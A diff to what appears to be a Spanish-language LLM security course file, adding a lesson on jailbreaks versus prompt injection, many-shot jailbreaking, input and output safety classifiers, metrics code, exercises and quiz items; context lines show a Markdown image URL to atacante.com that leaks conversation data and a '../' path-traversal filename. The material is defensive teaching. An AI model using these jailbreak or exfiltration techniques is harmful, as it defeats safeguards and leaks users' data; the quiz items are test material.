@@ -4706,6 +4706,7 @@ v8 {'copio': 3, 'edito': 1, 'regenero': 1} señal=+0.50</code></pre>
     'Evitar la agencia excesiva y la filtración del system prompt: mínimo privilegio, autorización fuera del modelo y nada secreto en el prompt',
     'Reconocer el envenenamiento de datos en el entrenamiento y en el RAG, y aplicar defensas por origen y confianza de las fuentes',
     'Tratar la salida del modelo como entrada no confiable: escapar, parametrizar y validar según dónde se use',
+    'Distinguir jailbreak de prompt injection y usar clasificadores de entrada y salida, midiendo bloqueos y rechazos de más',
   ],
   lecciones: [
     { titulo: 'Ataques a sistemas con LLMs', html: `
@@ -5003,6 +5004,35 @@ Error: ruta fuera de la carpeta permitida
       <p><strong>Ojo con el Markdown:</strong> muchas apps de chat muestran la respuesta como Markdown. Una imagen <code>![](https://atacante.com/x?d=DATOS)</code> hace que el navegador pida esa URL solo, sin que nadie haga clic, y así se pueden filtrar datos de la conversación. Limitá las imágenes a dominios tuyos o mostralas solo después de que el usuario las apruebe.</p>
       <p>Por ejemplo, un asistente interno generaba SQL para consultas de ventas y lo ejecutaba con el usuario administrador. Un documento con instrucciones escondidas logró que generara un <code>DELETE</code>. Lo arreglaron con un usuario de base de datos de solo lectura, una lista de tablas permitidas y consultas que se validan antes de correr.</p>
     ` },
+    { titulo: 'Jailbreaks y clasificadores de seguridad: filtrar lo que entra y lo que sale', html: `
+      <p class="idea">Pensalo así: el entrenamiento del modelo es la educación de un empleado; sabe qué no debe hacer. Pero un estafador hábil puede convencerlo. Por eso los bancos además ponen un guardia en la puerta y revisan los paquetes que salen. Los clasificadores de seguridad son ese guardia: no dependen de que el modelo no se deje convencer.</p>
+      <p><strong>Jailbreak no es lo mismo que prompt injection.</strong> En un jailbreak, el propio usuario intenta que el modelo haga algo que no debería (dar instrucciones peligrosas, saltear sus reglas). En la prompt injection, las instrucciones maliciosas vienen escondidas en un dato que procesa tu app. Las defensas se parecen, pero el atacante es distinto.</p>
+      <p><strong>Un ejemplo de por qué el entrenamiento solo no alcanza:</strong> Anthropic describió el <em>many-shot jailbreaking</em>. Se llena el contexto con cientos de diálogos falsos en los que un "asistente" responde preguntas peligrosas, y al final va la pregunta real. Con pocos diálogos el modelo se niega; con muchos (probaron hasta 256), aprende del patrón y responde. Las ventanas de contexto largas hicieron posible este ataque. Una técnica de clasificar y modificar el prompt antes de pasarlo al modelo bajó la tasa de éxito de un caso de 61% a 2%.</p>
+      <p><strong>Clasificadores de entrada y de salida.</strong> Son modelos aparte que revisan lo que entra al LLM y lo que sale de él:</p>
+      <ul>
+        <li><strong>Llama Guard</strong> (Meta, 2023) es un modelo abierto entrenado con una taxonomía de riesgos para clasificar tanto los pedidos de los usuarios como las respuestas del modelo.</li>
+        <li><strong>Constitutional Classifiers</strong> (Anthropic): clasificadores de entrada y salida entrenados con datos sintéticos generados a partir de una lista de qué está permitido y qué no. En su prueba con jailbreaks avanzados, sin clasificadores el ataque funcionaba el 86% de las veces; con ellos, el 4,4%. El costo: un aumento de 0,38% en rechazos de pedidos inocentes (no significativo estadísticamente) y 23,7% más de cómputo.</li>
+      </ul>
+      <p><strong>Medí siempre las dos caras.</strong> Un filtro que bloquea todo es perfectamente seguro e inútil. Necesitás un conjunto de ataques y uno de pedidos normales:</p>
+      <pre><code># resultado del filtro en dos conjuntos de prueba: True = bloqueado
+ataques  = [True, True, False, True, True, True, False, True, True, True]   # 10 jailbreaks
+benignos = [False] * 97 + [True] * 3                                        # 100 pedidos normales
+
+bloqueo = sum(ataques) / len(ataques)
+rechazo_de_mas = sum(benignos) / len(benignos)
+print(f"ataques bloqueados: {bloqueo:.0%}")
+print(f"pedidos normales rechazados por error: {rechazo_de_mas:.0%}")</code></pre>
+      <pre><code>Salida:
+ataques bloqueados: 80%
+pedidos normales rechazados por error: 3%</code></pre>
+      <table>
+        <tr><th>Decisión</th><th>Qué considerar</th></tr>
+        <tr><td>Solo entrada</td><td>Barato, pero no ve ataques que se arman a lo largo de la respuesta</td></tr>
+        <tr><td>Entrada y salida</td><td>Más robusto; con streaming, el de salida tiene que revisar mientras se genera</td></tr>
+        <tr><td>Umbral más estricto</td><td>Más ataques bloqueados, pero más usuarios legítimos frustrados</td></tr>
+      </table>
+      <p>Por ejemplo, un asistente de una farmacia online agregó un clasificador de entrada y de salida. En su conjunto de prueba bloqueaba el 92% de los intentos de obtener dosis peligrosas, pero también rechazaba el 8% de las preguntas normales sobre medicamentos. Ajustaron el umbral y sumaron ejemplos legítimos al entrenamiento del filtro hasta bajar los rechazos de más a 1%.</p>
+    ` },
   ],
   practica: [
     'Construí un agente que resume páginas web y probá atacarlo con prompt injection indirecta escondida en una página tuya. Después implementá defensas y medí cuántos ataques siguen funcionando.',
@@ -5014,6 +5044,7 @@ Error: ruta fuera de la carpeta permitida
     'Auditá un agente tuyo con una tabla por herramienta: qué funciones expone, con qué credencial y permisos corre, si actúa como el usuario o con una cuenta compartida, y qué acciones de alto impacto hace sin aprobación. Revisá también el system prompt buscando credenciales, reglas de negocio y roles. Corregí lo que encuentres y probá con 5 ataques de inyección que intenten usar la herramienta de más o extraer el prompt.',
     'En una copia de tu RAG, agregá 5 documentos falsos escritos para responder mal una pregunta concreta. Medí en 10 formulaciones de esa pregunta cuántas veces el sistema usa el texto falso, después aplicá separación de fuentes por confianza y volvé a medir.',
     'Buscá en tu app todos los lugares donde la salida del modelo se muestra, se ejecuta, se guarda o arma una ruta o consulta. Para cada uno anotá la defensa que tiene (escape, parámetros, validación, sandbox) y probá un ataque de ejemplo en los que no tengan ninguna.',
+    'Armá un conjunto de 30 intentos de jailbreak contra tu asistente y otro de 100 pedidos normales. Agregá un clasificador de entrada (por ejemplo un modelo de moderación o un LLM con una rúbrica) y medí el porcentaje de ataques bloqueados y de pedidos normales rechazados con 2 umbrales distintos.',
   ],
   recursos: [
     { t: 'OWASP GenAI Security Project (Top 10 para LLMs)', url: 'https://genai.owasp.org/' },
@@ -5034,6 +5065,9 @@ Error: ruta fuera de la carpeta permitida
     { t: 'Zou y otros — PoisonedRAG: Knowledge Corruption Attacks to Retrieval-Augmented Generation', url: 'https://arxiv.org/abs/2402.07867' },
     { t: 'OWASP — LLM04:2025 Data and Model Poisoning', url: 'https://genai.owasp.org/llmrisk/llm042025-data-and-model-poisoning/' },
     { t: 'OWASP — LLM05:2025 Improper Output Handling', url: 'https://genai.owasp.org/llmrisk/llm052025-improper-output-handling/' },
+    { t: 'Anthropic — Many-shot jailbreaking', url: 'https://www.anthropic.com/research/many-shot-jailbreaking' },
+    { t: 'Anthropic — Constitutional Classifiers', url: 'https://www.anthropic.com/research/constitutional-classifiers' },
+    { t: 'Inan y otros — Llama Guard (paper)', url: 'https://arxiv.org/abs/2312.06674' },
   ],
   quiz: [
     { q: '¿Qué es prompt injection indirecta?', opciones: ['Cuando el usuario insulta al modelo', 'Instrucciones maliciosas ocultas en contenido externo que el modelo procesa', 'Un error de la API', 'Usar un prompt demasiado largo'], correcta: 1, explicacion: 'El atacante no habla con tu sistema: deja instrucciones en una web, mail o documento que tu agente lee. Un usuario que insulta al modelo tienta como respuesta porque es "ataque", pero eso es interacción directa; lo indirecto es que la orden llega escondida en datos.' },
@@ -5084,6 +5118,11 @@ Error: ruta fuera de la carpeta permitida
     { q: 'Tu agente guarda archivos con el nombre que elige el modelo, y aparece "../../config/claves.env". ¿Qué hacés?', opciones: ['Guardarlo igual', 'Pedirle al modelo nombres más cortos', 'Resolver la ruta y verificar que quede dentro de la carpeta permitida antes de escribir', 'Cambiar de modelo'], correcta: 2, explicacion: 'Validar la ruta resuelta bloquea los ../ y similares. Cambiar de modelo tienta, pero cualquier modelo puede ser manipulado: la defensa tiene que estar en el código.' },
     { q: 'Tu chat muestra Markdown y un documento malicioso hace que el modelo escriba una imagen con una URL externa que incluye datos de la conversación. ¿Qué pasa y cómo lo evitás?', opciones: ['Nada: las imágenes no envían datos', 'El navegador pide esa URL solo y filtra los datos; limitás las imágenes a dominios propios o pedís aprobación', 'Solo afecta si el usuario hace clic', 'Se arregla bajando la temperatura'], correcta: 1, explicacion: 'Cargar una imagen es un pedido HTTP automático. "Solo si hace clic" tienta porque así funcionan los links, pero las imágenes se cargan sin que nadie toque nada.' },
     { q: 'Según OWASP, ¿con qué actitud conviene tratar la salida de un LLM que pasa a otros sistemas?', opciones: ['Confianza total, porque es tu modelo', 'Confianza si el prompt es bueno', 'Revisarla solo en desarrollo', 'Como la de cualquier usuario: confianza cero, validando y escapando según dónde se use'], correcta: 3, explicacion: 'El modelo puede estar influido por entradas que no controlás. "Es tu modelo" tienta, pero lo que escribe depende también de lo que le llega de afuera.' },
+    { q: 'Un usuario escribe un pedido elaborado para que tu asistente le dé instrucciones peligrosas que normalmente rechaza. ¿Qué tipo de ataque es?', opciones: ['Un jailbreak: el propio usuario intenta saltear las reglas del modelo', 'Prompt injection', 'Envenenamiento de datos', 'Denial of Wallet'], correcta: 0, explicacion: 'En el jailbreak el atacante es el usuario. Prompt injection tienta porque también son instrucciones maliciosas, pero ahí vienen escondidas en un dato que procesa la app.' },
+    { q: 'Un atacante llena el contexto con cientos de diálogos falsos donde un asistente responde preguntas peligrosas, y al final hace la suya. ¿Por qué puede funcionar?', opciones: ['Porque el modelo se cansa', 'Porque el contexto se borra', 'Porque con muchos ejemplos el modelo aprende el patrón dentro del contexto y lo sigue, aunque su entrenamiento diga que no', 'No puede funcionar'], correcta: 2, explicacion: 'Es el many-shot jailbreaking: los modelos aprenden de los ejemplos del contexto. "El modelo se cansa" tienta como explicación humana, pero es aprendizaje en contexto, no cansancio.' },
+    { q: 'Tu filtro de seguridad bloquea el 100% de los ataques en tus pruebas. ¿Qué te falta medir?', opciones: ['Nada', 'La velocidad del modelo', 'El largo de las respuestas', 'Cuántos pedidos normales rechaza por error'], correcta: 3, explicacion: 'Un filtro que bloquea todo también bloquea lo legítimo. "Nada" tienta por el 100%, pero sin medir los rechazos de más no sabés si el producto sigue siendo útil.' },
+    { q: 'Según Anthropic, ¿qué costo tuvieron los Constitutional Classifiers en su prueba?', opciones: ['Un aumento de 0,38% en rechazos de pedidos inocentes y 23,7% más de cómputo', 'Ninguno', 'El doble de rechazos', 'Que el modelo responda en otro idioma'], correcta: 0, explicacion: 'La defensa tiene costos medidos, aunque chicos. "Ninguno" tienta porque los rechazos de más no fueron significativos, pero el cómputo extra sí es un costo real.' },
+    { q: 'Tu asistente responde con streaming y querés un clasificador de salida. ¿Qué tenés que resolver?', opciones: ['Nada, funciona igual', 'Desactivar el streaming siempre', 'Revisar el texto mientras se genera, para poder cortar antes de que el usuario vea algo dañino', 'Revisar solo el primer token'], correcta: 2, explicacion: 'Con streaming el usuario lee mientras se genera. Desactivarlo tienta por simple, pero empeora mucho la experiencia: lo habitual es revisar por tramos y cortar si hace falta.' },
   ],
 },
 {
